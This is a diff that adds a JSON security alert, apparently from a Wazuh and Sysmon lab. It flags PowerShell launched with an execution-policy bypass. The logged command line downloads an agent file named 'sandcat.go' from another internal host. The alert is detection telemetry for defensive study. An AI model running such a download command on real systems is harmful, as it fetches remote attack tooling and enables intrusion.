@@ -1,0 +1,28 @@
+{
+  "timestamp": "2026-12-15T22:40:51.087+0000",
+  "rule": {
+    "level": 12,
+    "description": "Powershell process spawned with encoded/suspicious command line",
+    "id": "92057",
+    "mitre": {"id": ["T1059.001", "T1027"], "tactic": ["Execution", "Defense Evasion"], "technique": ["PowerShell", "Obfuscated Files or Information"]},
+    "groups": ["sysmon", "sysmon_eid1_detections", "windows"]
+  },
+  "agent": {"id": "002", "name": "windows-sysmon", "ip": "10.8.0.5"},
+  "manager": {"name": "wazuh-manager"},
+  "id": "1734302451.1032001",
+  "data": {
+    "win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "DESKTOP-P4"},
+      "eventdata": {
+        "ruleName": "technique_id=T1059.001,technique_name=PowerShell",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "commandLine": "powershell.exe -ExecutionPolicy Bypass -C \"$server='http://10.8.0.4:8888';$url=\"$server/file/download\";$wc=New-Object System.Net.WebClient;$wc.Headers.add('file','sandcat.go');$data=$wc.DownloadData($url)\"",
+        "parentImage": "C:\\Windows\\System32\\cmd.exe",
+        "parentCommandLine": "cmd.exe /c powershell.exe",
+        "hashes": "SHA1=6CBCE4A295C163791B60FC23D285E6D84F28EE4C,MD5=7353F60B1739074EB17C5F4DDDEFE239,SHA256=DE96A6E69944335375DC1AC238336066889D9FFC7D73628EF4FE1B1B160AB32C,IMPHASH=741776AACCFC5B71FF59832DCDCACE0F",
+        "user": "DESKTOP-P4\\student", "integrityLevel": "Medium"
+      }
+    }
+  },
+  "location": "EventChannel"
+}
